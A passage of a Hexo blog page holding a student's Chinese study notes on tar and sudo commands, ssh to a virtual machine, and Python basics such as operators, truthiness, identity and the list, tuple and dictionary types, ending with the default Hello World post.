-<p>options 参数<br>基本操作选项<br>-c：创建一个新的归档文件。<br>-x：解压归档文件。<br>-t：列出归档文件的内容。<br>-r：向现有归档文件中追加文件。<br>-u：仅追加比归档文件中已有文件更新的文件。<br>-d：找到归档文件中与文件系统不同步的差异。<br>-A：将一个 .tar 文件追加到另一个 .tar 文件中。<br>文件选择和排除<br>-f <file>：指定归档文件的名称（必须放在选项列表的最后）。<br>-C <directory>：切换到指定目录进行操作。<br>–exclude&#x3D;<pattern>：排除匹配指定模式的文件。<br>–exclude-from&#x3D;<file>：从指定文件读取要排除的模式。<br>–exclude-caches：排除目录中的缓存文件。<br>–exclude-backups：排除以 ~ 结尾的备份文件。<br>–exclude-vcs：排除版本控制系统生成的文件（如 .git、.svn 等）。<br>压缩和解压选项<br>-z：使用 gzip 压缩归档文件。<br>-j：使用 bzip2 压缩归档文件。<br>-J：使用 xz 压缩归档文件。<br>–lzip：使用 lzip 压缩归档文件。<br>–lzma：使用 lzma 压缩归档文件。<br>–lzop：使用 lzop 压缩归档文件。<br>–zstd：使用 zstd 压缩归档文件。<br>-a：自动选择压缩方式（基于归档文件的扩展名，如 .tar.gz、.tar.bz2 等）。<br>-I <command>：使用指定的压缩程序进行压缩或解压。</p>
-<p>例子：</p>
-<p>1.解压归档文件：解压名为 archive.tar 的归档文件，还原其中包含的文件和目录。<br>tar -xvf archive.tar<br>-x: 解压归档文件<br>-v: 显示详细输出，列出被解压的文件<br>-f: 指定要解压的归档文件的名称<br>2、压缩归档文件：将名为 directory 的目录打包成一个归档文件，然后使用 gzip 进行压缩，生成名为 archive.tar.gz 的文件。<br>tar -czvf archive.tar.gz directory<br>-c: 创建新的归档文件<br>-z: 使用 gzip 压缩归档文件<br>-v: 显示详细输出，列出被添加到归档中的文件<br>-f: 指定归档文件的名称<br>3、列出归档文件中的内容：列出名为 archive.tar 的归档文件中包含的所有文件和目录。<br>tar -tvf archive.tar<br>-t: 列出归档文件中的内容<br>-v: 显示详细输出，列出归档文件中的所有文件和目录<br>-f: 指定要列出内容的归档文件的名称<br>4、追加文件到已存在的归档中：将名为 newfile 的文件添加到已存在的名为 archive.tar 的归档文件中。<br>tar -rvf archive.tar newfile<br>-r: 向已存在的归档中追加文件<br>-v: 显示详细输出，列出被添加到归档中的文件<br>-f: 指定已存在的归档文件的名称<br>5、创建一个经过 gzip 压缩的归档文件：打包 directory 目录下的所有文件和子目录，并使用 gzip 压缩，生成名为 archive.tar.gz 的归档文件。<br>tar -zcvf archive.tar.gz directory<br>-z: 表示要使用 gzip 进行压缩。<br>-c: 表示创建新的归档文件。<br>-v: 表示详细输出，列出被添加到归档中的文件。<br>-f archive.tar.gz: 指定归档文件的名称为 archive.tar.gz。<br>6、解压一个已经被 gzip 压缩的归档文件：解压 example.tar.gz 文件，并在当前目录下恢复其中包含的文件和目录。<br>tar -zxvf example.tar.gz<br>-z: 表示要使用 gzip 解压归档文件。<br>-x: 表示解压操作。<br>-v: 表示详细输出，列出被解压的文件。<br>-f example.tar.gz: 指定要解压的归档文件的名称为 example.tar.gz。</p>
-<p>28.sudo</p>
-<p>添加用户</p>
-<p>sudo useradd 用户名</p>
-<p>切换用户</p>
-<p>sudo用户名</p>
-<p>在当前用户使用root权限执行命令</p>
-<p>29.主机ssh虚拟机</p>
-<p>ssh 用户名@虚拟机ip</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E5%9B%9B%E7%AB%A0/" data-id="cmx3cy1xp000a0k8f19embvtv" data-title="计算机网络学习笔记-第四章" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/linux/" rel="tag">linux</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-计算机网络学习笔记-第三章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%89%E7%AB%A0/" class="article-date">
-  <time class="dt-published" datetime="2026-11-27T01:40:00.000Z" itemprop="datePublished">2026-11-27</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/py/">py</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%89%E7%AB%A0/">计算机网络学习笔记-第三章</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p>Day3:</p>
-<p>1.疑点：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">print &quot;1 - c 的值为：&quot;, c</span><br></pre></td></tr></table></figure>
-
-<p>拆开看：</p>
-<ul>
-<li><code>&quot;1 - c 的值为：&quot;</code> → 双引号包起来的是<strong>字符串文本</strong>，里面写啥就原样输出，所以里面这个 <code>c</code> 永远就是字母 c，不会自动变成数字；</li>
-<li>逗号后面单独的 <code>c</code> → 这个才是变量，程序会读取变量 c 里面存的数字，打印在后面。</li>
-</ul>
-<p>2.运算符<br>**a.&amp;**（有零为零无零为一）<br>按位与运算符：参与运算的两个值,如果两个相应位都为1,则该位的结果为1,否则为0</p>
-<p>**b.|**（有一为一无一为零）<br>按位或运算符：只要对应的二个二进位有一个为1时，结果位就为1。</p>
-<p><strong>c.^</strong>(相异为一相同为零)<br>按位异或运算符：当两对应的二进位相异时，结果为1</p>
-<p><strong>d.~</strong><br>按位取反运算符：将二进制表示中的每一位取反，0 变为 1，1 变为 0。<del>x 类似于 -x-1<br>(</del>a ) 输出结果 -61 ，二进制解释： 1100 0011 (以补码形式表示)，在一个有符号二进制数的补码形式。</p>
-<p>e.&lt;&lt;**<br>左移动运算符：运算数的各二进位全部左移若干位，由 &lt;&lt; 右边的数字指定了移动的位数，<u>高位丢弃</u>，<u>低位补零</u>。</p>
-<p>例子</p>
-<p>a &#x3D; 60            # 60 &#x3D; 0011 1100<br>b &#x3D; 13            # 13 &#x3D; 0000 1101<br>c &#x3D; 0</p>
-<p>c &#x3D; a &amp; b;        # 12 &#x3D; 0000 1100<br>print “1 - c 的值为：”, c</p>
-<p>c &#x3D; a | b;        # 61 &#x3D; 0011 1101<br>print “2 - c 的值为：”, c</p>
-<p>c &#x3D; a ^ b;        # 49 &#x3D; 0011 0001<br>print “3 - c 的值为：”, c</p>
-<p>c &#x3D; ~a;           # -61 &#x3D; 1100 0011<br>print “4 - c 的值为：”, c</p>
-<p>c &#x3D; a &lt;&lt; 2;       # 240 &#x3D; 1111 0000<br>print “5 - c 的值为：”, c</p>
-<p>c &#x3D; a &gt;&gt; 2;       # 15 &#x3D; 0000 1111<br>print “6 - c 的值为：”, c<br>以上实例输出结果：<br>1 - c 的值为： 12<br>2 - c 的值为： 61<br>3 - c 的值为： 49<br>4 - c 的值为： -61<br>5 - c 的值为： 240<br>6 - c 的值为： 15</p>
-<p>3.Python 里的假（Falsey &#x2F; 假值）</p>
-<p>在 <code>and</code>、<code>or</code>、<code>if</code> 判断里，<strong>下面这些东西都会被当成 “假”</strong>，其余全部是真：</p>
-<ol>
-<li><code>False</code>（布尔假）</li>
-<li>数字：<code>0</code>、<code>0.0</code>、<code>0j</code>（复数 0）</li>
-<li>空容器：<code>&quot;&quot;</code> 空字符串、<code>[]</code> 空列表、<code>()</code> 空元组、<code>&#123;&#125;</code> 空字典、<code>set()</code> 空集合</li>
-<li><code>None</code>（空对象）</li>
-</ol>
-<p>✅ 一句话：<strong>空的、0、False、None，都是假值</strong></p>
-<p>剩下的全部是真值（True）</p>
-<ul>
-<li>非 0 数字：<code>1</code>、<code>-5</code>、<code>3.14</code></li>
-<li>非空字符串：<code>&quot;0&quot;</code>、<code>&quot;abc&quot;</code>（注意：字符 “0” 是真！只有空字符串 “” 才是假）</li>
-<li>有内容的列表、元组、字典、集合：<code>[0]</code>、<code>&#123;1:2&#125;</code> 都是真</li>
-</ul>
-<p>容易踩坑重点</p>
-<p><code>&quot;0&quot;</code> 是<strong>真</strong>！它不是空字符串，是里面有字符<code>0</code>，很多人在这里搞错。</p>
-<p>Python and &#x2F;or&#x2F;not 逻辑运算符详解</p>
-<p>先记住一个核心：<strong>Python 的 and、or 不是只返回 True&#x2F;False，会做短路求值，直接返回其中一个原值</strong></p>
-<blockquote>
-<p>先假设表里例子：<code>a=10，b=20</code>（和表格实例匹配）</p>
-</blockquote>
-<p>4.x and y&#96; 逻辑与</p>
-<p>描述：</p>
-<blockquote>
-<p>如果 x 是假（False、0、空字符串、None 等），直接返回 x； 如果 x 是真，<strong>返回 y</strong>。</p>
-</blockquote>
-<p>原理：<code>and</code> 需要两边都为真，整体才为真。</p>
-<ul>
-<li>左边 x 已经是假 → 整个表达式一定假，直接返回 x（短路，不看 y）</li>
-<li>左边 x 是真 → 最终真假由 y 决定，所以返回 y</li>
-</ul>
-<p>例子：<code>a=10，b=20</code> <code>a and b</code> → x&#x3D;10（真），所以返回 y&#x3D;20</p>
-<p>5.x or y&#96; 逻辑或</p>
-<p>描述：</p>
-<blockquote>
-<p>如果 x 是真（非 0、非空），直接返回 x； 如果 x 是假，返回 y。</p>
-</blockquote>
-<p>原理：<code>or</code> 只要一个为真，整体就真。</p>
-<ul>
-<li>左边 x 已经是真 → 整个表达式一定真，直接返回 x（短路，不看 y）</li>
-<li>左边 x 是假 → 结果由 y 决定，返回 y</li>
-</ul>
-<p>例子：<code>a=10，b=20</code> <code>a or b</code> → x&#x3D;10（真），直接返回 x&#x3D;10</p>
-<blockquote>
-<p>⚠️ 表格这句话写的 “如果 x 是非 0，返回 x” 是简化说法，本质就是 x 为真值就返回 x。</p>
-</blockquote>
-<p>6.<code>not x</code> 逻辑非</p>
-<p>这个和上面两个不一样：<strong>not 永远只返回布尔值 True &#x2F; False</strong></p>
-<ul>
-<li>x 为真 → <code>not x</code> → False</li>
-<li>x 为假 → <code>not x</code> → True</li>
-</ul>
-<p>例子：<code>not (a and b)</code> <code>a and b</code> 结果是 20（20 是真值），所以 <code>not 20</code> → False</p>
-<p>什么时候你看到 True &#x2F; False？两种情况</p>
-<p>情况①：用了 not</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">print(not [1,2]) # False</span><br></pre></td></tr></table></figure>
-
-<p>情况②：手动用 bool () 强制转换</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">res = 10 and 20</span><br><span class="line">print(res)          # 20（原值）</span><br><span class="line">print(bool(res))    # True（转成布尔）</span><br></pre></td></tr></table></figure>
-
-<p>情况③：放在 if 里面（隐形转换，但是表达式本身没变）</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">if 10 and 20:</span><br><span class="line">    print(&quot;成立&quot;)</span><br></pre></td></tr></table></figure>
-
-<p>这里 <code>10 and 20</code> 的结果依然是 <code>20</code>，只是 if 偷偷把它当成真值判断，<strong>表达式本身并没有变成 True</strong>。</p>
-<ol start="7">
-<li></li>
-</ol>
-<p>Python 成员运算符：<code>in</code> 和 <code>not in</code></p>
-<p>作用：<strong>判断一个元素是不是在某个容器（序列）里面，结果只会返回 True &#x2F; False</strong><br>支持的容器：字符串、列表、元组、集合等</p>
-<ol>
-<li><code>in</code></li>
-</ol>
-<blockquote>
-<p>如果值在序列里面 → 返回 <code>True</code>；不在 → <code>False</code><br>语法：<code>x in y</code>，意思：x 是否存在于 y 中</p>
-</blockquote>
-<p>示例：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">lst = [10,20,30]</span><br><span class="line">print(10 in lst)   # True，10 在列表里</span><br><span class="line">print(99 in lst)   # False，99 不在列表里</span><br><span class="line"></span><br><span class="line">s = &quot;hello&quot;</span><br><span class="line">print(&quot;e&quot; in s)    # True，字符 e 在字符串里</span><br></pre></td></tr></table></figure>
-
-<ol start="2">
-<li><code>not in</code></li>
-</ol>
-<blockquote>
-<p>和 <code>in</code> 反过来：<strong>不在里面 → True；在里面 → False</strong><br>语法：<code>x not in y</code>，意思：x 是否不在 y 中</p>
-</blockquote>
-<p>示例：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">lst = [10,20,30]</span><br><span class="line">print(99 not in lst)  # True，99 不在列表</span><br><span class="line">print(10 not in lst)  # False，10 是存在的</span><br></pre></td></tr></table></figure>
-
-<p>小注意点</p>
-<ul>
-<li>字符串里用 <code>in</code> 是<strong>字符、子串匹配</strong></li>
-</ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">print(&quot;he&quot; in &quot;hello&quot;) # True，子串 he 存在</span><br></pre></td></tr></table></figure>
-
-<ul>
-<li>列表里是<strong>完整元素匹配</strong>，不能匹配一部分</li>
-</ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">print(1 in [10,20]) # False，列表里没有单独的1</span><br></pre></td></tr></table></figure>
-
-<p>8.print用法回顾：</p>
-<ul>
-<li>有英文引号 <code>&quot; &quot;</code> &#x2F; <code>&#39; &#39;</code>：<strong>原样打印文字</strong></li>
-<li>没有引号，里面有 <code>in</code>、<code>+</code>、<code>-</code>、<code>&gt;</code> 这些：<strong>先算结果，再打印结果</strong></li>
-</ul>
-<p>9.is 和 &#x3D;&#x3D; 的区别</p>
-<ul>
-<li><strong><code>==</code><strong>：比较</strong>值是否相等</strong>（看内容一不一样）</li>
-<li><strong><code>is</code><strong>：比较</strong>是不是同一个对象</strong>（看内存地址是不是同一块，<code>id()</code> 相同）</li>
-</ul>
-<blockquote>
-<p><code>is</code> 也叫身份运算符，配套还有 <code>is not</code></p>
-</blockquote>
-<p>举例子</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">a = [1,2,3]</span><br><span class="line">b = [1,2,3]</span><br><span class="line"></span><br><span class="line">print(a == b)   # 值一样 → True</span><br><span class="line">print(a is b)   # 两块不同内存，不是同一个对象 → False</span><br><span class="line">print(id(a))</span><br><span class="line">print(id(b))</span><br></pre></td></tr></table></figure>
-
-<p>输出示例：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">True</span><br><span class="line">False</span><br><span class="line">140xxxx111</span><br><span class="line">140xxxx222</span><br></pre></td></tr></table></figure>
-
-<p>虽然内容一模一样，但是是两个独立的列表，所以 <code>is</code> 是 False。</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">c = a</span><br><span class="line">print(a == c)  # True</span><br><span class="line">print(a is c)  # True，c 和 a 指向同一块内存</span><br><span class="line">print(id(a) == id(c)) # True</span><br></pre></td></tr></table></figure>
-
-<p>补充：</p>
-<p>Python 对 <strong>-5 ~ 256 的整数</strong>做了缓存，这些数字会复用同一个内存，所以这里 <code>is</code> 也会是 True：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">x = 10</span><br><span class="line">y = 10</span><br><span class="line">print(x is y) # True</span><br><span class="line"></span><br><span class="line">m = 300</span><br><span class="line">n = 300</span><br><span class="line">print(m == n) # True</span><br><span class="line">print(m is n) # False（不在缓存空间，独立对象）</span><br></pre></td></tr></table></figure>
-
-<ol start="10">
-<li></li>
-</ol>
-<p><img src="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%89%E7%AB%A0/2026-11-24-174519.png" alt="屏幕截图 2026-11-24 174519"></p>
-<p>11.条件,循环while，for语句</p>
-<blockquote>
-<p>重点规则： <code>while</code>、<code>for</code>、<code>if</code>、<code>def</code> 这一类语句，<strong>行末尾一定要加英文冒号 <code>:</code><strong>，冒号代表后面是缩进的代码块。 冒号是英文半角的 <code>:</code>，不能写成中文冒号 <code>：</code>冒号之后，下一行代码</strong>一定要缩进（4 个空格 &#x2F; Tab）</strong></p>
-</blockquote>
-<p><img src="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%89%E7%AB%A0/2026-11-24-214756.png" alt="屏幕截图 2026-11-24 214756"></p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%89%E7%AB%A0/" data-id="cmx3cy1xo00090k8ffgeq0v76" data-title="计算机网络学习笔记-第三章" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/python/" rel="tag">python</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-计算机网络学习笔记-第二章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%8C%E7%AB%A0/" class="article-date">
-  <time class="dt-published" datetime="2026-11-27T01:30:00.000Z" itemprop="datePublished">2026-11-27</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/py/">py</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%8C%E7%AB%A0/">计算机网络学习笔记-第二章</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p>Day2:</p>
-<p>1.VScode的安装 基础使用 界面功能</p>
-<p>2.python<strong>变量</strong>赋值：每个变量在使用前都必须赋值，变量赋值以后该变量才会被创建。</p>
-<p>等号 &#x3D; 用来给变量赋值。</p>
-<p>等号 &#x3D; 运算符左边是一个变量名，等号 &#x3D; 运算符右边是存储在变量中的值<img src="2026-11-23-171011.png" alt="屏幕截图 2026-11-23 171011" style="zoom:25%;" /></p>
-<p>3.Python有五个标准的数据类型：<br>Numbers（数字）<br>String（字符串）<br>List（列表）<br>Tuple（元组）<br>Dictionary（字典）</p>
-<p>Python支持四种不同的数字类型：<br>int（有符号整型）<br>long（长整型，也可以代表八进制和十六进制）<br>float（浮点型）<br>complex（复数）</p>
-<p>4.del</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">a = 10</span><br><span class="line">b = 20</span><br><span class="line">del a, b</span><br></pre></td></tr></table></figure>
-
-<p>含义：<strong>同时删除变量 a、变量 b 这两个名字</strong></p>
-<ul>
-<li>逗号是<code>del</code>语法自带的分隔符</li>
-<li>删掉之后，<code>a</code>和<code>b</code>都不能再用，<code>print(a)</code>、<code>print(b)</code>都会报<code>NameError</code></li>
-<li>这是文档 <code>del var1[,var2...]</code> 对应的标准用法</li>
-</ul>
-<p>❌ <code>del [a, b]</code></p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">a = 10</span><br><span class="line">b = 20</span><br><span class="line">del [a, b]</span><br></pre></td></tr></table></figure>
-
-<p>含义：先临时创建一个列表 <code>[a,b]</code>，然后<strong>删除这个临时列表本身</strong> 👉 重点：<strong>变量 a、b 还在！没有被删掉！</strong></p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">a = 10</span><br><span class="line">b = 20</span><br><span class="line">del [a, b]</span><br><span class="line">print(a)  # 依然可以输出10，a还存在</span><br></pre></td></tr></table></figure>
-
-<p>因为： <code>[a,b]</code> 是新建了一个列表对象，里面存的是 10、20；<code>del</code> 只把这个临时列表删掉，<strong>不会删除 a、b 这两个变量名</strong></p>
-<h3 id="5"><a href="#5" class="headerlink" title="5."></a>5.</h3><p><strong>字符串的截断</strong>**<img src="2026-11-23-171542.png" alt="屏幕截图 2026-11-23 171542" style="zoom:25%;" /></p>
-<p>6.<strong>python列表</strong></p>
-<p>它支持字符，数字，字符串甚至可以包含列表（即嵌套</p>
-<p>列表用 [ ] 标识，是 python 最通用的复合数据类型。</p>
-<p>*python列表截取可以接收第三个参数，参数作用是截取的步长，以下实例在索引 1 到索引 4 的位置并设置为步长为 2（间隔一个位置）来截取字符串：<img src="2026-11-23-164527.png" alt="屏幕截图 2026-11-23 164527" style="zoom:25%;" /></p>
-<h3 id="元组-vs-列表对比"><a href="#元组-vs-列表对比" class="headerlink" title="元组 vs 列表对比"></a>元组 vs 列表对比</h3><ul>
-<li>元组：用 <code>()</code> 包裹，<strong>不可变（immutable）</strong><br>创建之后，里面每一个元素不能修改、不能新增、不能删除。</li>
-<li>列表：用 <code>[]</code> 包裹，<strong>可变（mutable）</strong><br>创建之后，可以通过下标修改其中任意一个元素。</li>
-</ul>
-<p><strong>7.字典</strong>“{ }”标识。字典由索引(key)和它对应的值value组成<img src="2026-11-23-170431.png" alt="屏幕截图 2026-11-23 170431" style="zoom:25%;" /></p>
-<ol start="8">
-<li></li>
-</ol>
-<img src="2026-11-23-175803.png" alt="屏幕截图 2026-11-23 175803" style="zoom:25%;" />
-
-
-
-<img src="2026-11-23-175953.png" alt="屏幕截图 2026-11-23 175953" style="zoom:25%;" />
-
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%8C%E7%AB%A0/" data-id="cmx3cy1xp000c0k8fb4ir22c6" data-title="计算机网络学习笔记-第二章" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/python/" rel="tag">python</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-计算机网络学习笔记-第一章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/26/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%80%E7%AB%A0/" class="article-date">
-  <time class="dt-published" datetime="2026-11-25T16:34:40.000Z" itemprop="datePublished">2026-11-26</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/py/">py</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/26/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%80%E7%AB%A0/">计算机网络学习笔记-第一章</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p>Day1：</p>
-<p>1.pycharm的安装与基础使用 <img src="2026-11-22-160240.png" style="zoom:25%;" /></p>
-<p>2.了解了字面量（常见的有整数浮点数字符串三类）（字面量就是代码中被写在代码中固定的值）</p>
-<p>3.如何基于print语句完成各种字面量的输出，输出多个内容是要用逗号隔开</p>
-<p>4..认识了什么是变量 ，type语句，变量是用来贮存数据的   print（a,b,c,d….)    输出字符串是要加双引号print(“aaaaa”)  int float不用   变量没有类型，但是他储存的数据有类型 <img src="2026-11-22-170625.png" style="zoom:25%;" />  </p>
-<ol start="5">
-<li>type语句是用来查看数据类型的   python程序开发的三种方法  a.Win+R  cmd 输入python 执行单行代码&#x2F;创建py文件 在终端里执行python文件      b.pycharm</li>
-</ol>
-<p><img src="/2026/11/26/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%80%E7%AB%A0/2026-11-22-155008.png" alt="屏幕截图 2026-11-22 154453"></p>
-<p><img src="/2026/11/26/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%80%E7%AB%A0/2026-11-22-172615.png" alt="屏幕截图 2026-11-22 172615"></p>
-<p>6. </p>
-<p><img src="/2026/11/26/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%80%E7%AB%A0/2026-11-24-172703.png" alt="img"></p>
-<p>注意：</p>
-<p>1.在终端中运行python文件时不要进入python直接在cmd里</p>
-<p>2.上图的错误主要是路径问题</p>
-<p>python Untitled.py  你只写文件名，系统会在当前这个文件夹（C:\Users\王欣旖）里面找 Untitled.py，但是这个文件实际放在  D:\python2\ ，C盘里根本没有这个文件，所以报错： No such file or directory （找不到文件）</p>
-<ol>
-<li>python D:\python2\Untitled.py  你写了完整绝对路径，直接告诉Python去D盘这个位置找文件，不管终端现在在哪，都能定位到，所以成功输出了  hello</li>
-</ol>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/11/26/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B8%80%E7%AB%A0/" data-id="cmx3cy1xk00020k8f4vfdawut" data-title="计算机网络学习笔记-第一章" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/pycharm/" rel="tag">pycharm</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-hello-world" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/25/hello-world/" class="article-date">
-  <time class="dt-published" datetime="2026-11-25T13:22:01.823Z" itemprop="datePublished">2026-11-25</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/25/hello-world/">Hello World</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p>Welcome to <a target="_blank" rel="noopener" href="https://hexo.io/">Hexo</a>! This is your very first post. Check <a target="_blank" rel="noopener" href="https://hexo.io/docs/">documentation</a> for more info. If you get any problems when using Hexo, you can find the answer in <a target="_blank" rel="noopener" href="https://hexo.io/docs/troubleshooting.html">troubleshooting</a> or you can ask me on <a target="_blank" rel="noopener" href="https://github.com/hexojs/hexo/issues">GitHub</a>.</p>
